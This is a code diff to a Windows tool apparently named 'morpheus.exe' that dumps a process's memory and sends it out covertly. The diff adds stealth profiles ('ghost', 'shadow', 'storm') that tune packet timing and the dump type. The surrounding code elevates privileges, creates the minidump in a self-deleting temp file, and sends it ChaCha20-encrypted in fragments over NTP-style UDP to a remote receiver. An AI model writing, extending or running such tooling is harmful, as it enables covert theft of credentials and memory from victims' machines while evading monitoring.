@@ -23,13 +23,27 @@
 #define BLOCK_K             16      // data fragments per FEC block
 #define BLOCK_M              5      // parity fragments per FEC block (31% overhead, handles 10% loss + retx)
 #define MAX_RETRANS          3      // max feedback/retransmit cycles
-#define BASE_DELAY_MIN       2      // min ms between packets (Shadow profile)
-#define BASE_DELAY_MAX       5      // max ms between packets
 #define FEEDBACK_TIMEOUT  5000      // ms to wait for feedback
 #define FEEDBACK_PORT      124      // port for retransmission feedback
-#define SOCKET_RCVBUF_SIZE (1<<20)
 
 #define MIN(a,b) (((a)<(b))?(a):(b))
+
+// Operational profiles
+typedef struct {
+    const char *name;
+    int delay_min;    // ms between packets
+    int delay_max;
+    int dump_type;    // MINIDUMP_TYPE value
+} Profile;
+
+// MiniDumpWithDataSegs=1, MiniDumpWithFullMemory=2
+static const Profile PROFILES[] = {
+    {"ghost",  3000, 5000, 1},  // stealth: slow, targeted dump
+    {"shadow",    2,    5, 1},  // balanced: fast, targeted dump (default)
+    {"storm",     0,    1, 2},  // speed: no delay, full dump
+};
+#define NUM_PROFILES 3
+#define DEFAULT_PROFILE 1  // shadow
 
 // =======================
 //   CHACHA20
@@ -145,6 +159,7 @@ static void rs_encode_block(const uint8_t fragments[][FRAGMENT_DATA_SIZE], int k
 // =======================
 static SOCKET ntp_sock = INVALID_SOCKET;
 static uint8_t g_key[32]; // ChaCha20 256-bit PSK
+static const Profile *g_profile = &PROFILES[DEFAULT_PROFILE];
 
 // =======================
 //   PRIVILEGE ELEVATION
@@ -218,8 +233,7 @@ static BOOL DumpProcessToMemory(DWORD pid, char **dumpBuf, size_t *dumpSize) {
                             CREATE_ALWAYS, FILE_ATTRIBUTE_TEMPORARY|FILE_FLAG_DELETE_ON_CLOSE, NULL);
     if (hf == INVALID_HANDLE_VALUE) { CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
 
-    // ponytail: MiniDumpWithDataSegs for smaller targeted dump; FullMemory if you need everything
-    BOOL ok = pDump(hProc, pid, hf, MiniDumpWithFullMemory, NULL, NULL, NULL);
+    BOOL ok = pDump(hProc, pid, hf, (MINIDUMP_TYPE)g_profile->dump_type, NULL, NULL, NULL);
     if (!ok) {
         CloseHandle(hf); CloseHandle(hProc); FreeLibrary(hDbg);
         DeleteFileA(tmpFile);
@@ -411,7 +425,8 @@ static int SendCompressedDump(const char *ip, int port,
         int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
         SendDataFragment(ip, port, (uint32_t)seq,
                          (const uint8_t*)data + off, rem > 0 ? rem : 0);
-        Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
+        int d = g_profile->delay_max - g_profile->delay_min;
+        Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
     }
     free(order);
 
@@ -438,7 +453,8 @@ static int SendCompressedDump(const char *ip, int port,
         // send parity fragments
         for (int j = 0; j < BLOCK_M; j++) {
             SendFECFragment(ip, port, blockIdx, (uint32_t)j, parBuf[j]);
-            Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
+            int d = g_profile->delay_max - g_profile->delay_min;
+            Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
         }
 
         blockIdx++;
@@ -488,7 +504,8 @@ static void ProcessRetransmissions(const char *ip, int port,
             int rem = MIN((int)dataSize - doff, FRAGMENT_DATA_SIZE);
             SendDataFragment(ip, port, seq,
                              (const uint8_t*)data + doff, rem > 0 ? rem : 0);
-            Sleep((rand() % (BASE_DELAY_MAX - BASE_DELAY_MIN + 1)) + BASE_DELAY_MIN);
+            int d = g_profile->delay_max - g_profile->delay_min;
+            Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
         }
         printf("[+] Retransmitted %u fragments.\n", missingCount);
     }
@@ -532,10 +549,28 @@ int main(int argc, char **argv) {
         target_port = atoi(argv[2]);
         strncpy(keyHex, argv[3], 127);
     } else {
-        printf("Usage: morpheus.exe <receiver_ip> <receiver_port> <64-char-hex-key>\n");
-        printf("  Generate key: openssl rand -hex 32\n");
+        printf("Usage: morpheus.exe <ip> <port> <64-hex-key> [ghost|shadow|storm]\n");
+        printf("  Profiles: ghost (stealth, slow), shadow (balanced, default), storm (fast, full dump)\n");
+        printf("  Key:      openssl rand -hex 32\n");
         return 1;
     }
+
+    if (argc >= 5) {
+        int found = 0;
+        for (int i = 0; i < NUM_PROFILES; i++) {
+            if (_stricmp(argv[4], PROFILES[i].name) == 0) {
+                g_profile = &PROFILES[i];
+                found = 1;
+                break;
+            }
+        }
+        if (!found) {
+            printf("[!] Unknown profile '%s'. Use ghost, shadow, or storm.\n", argv[4]);
+            return 1;
+        }
+    }
+    printf("[*] Profile: %s (delay %d-%dms, dump type %d)\n",
+           g_profile->name, g_profile->delay_min, g_profile->delay_max, g_profile->dump_type);
 
     if (!ParseHexKey(keyHex, g_key)) {
         printf("[!] Invalid key. Provide 64 hex chars (256-bit).\n");
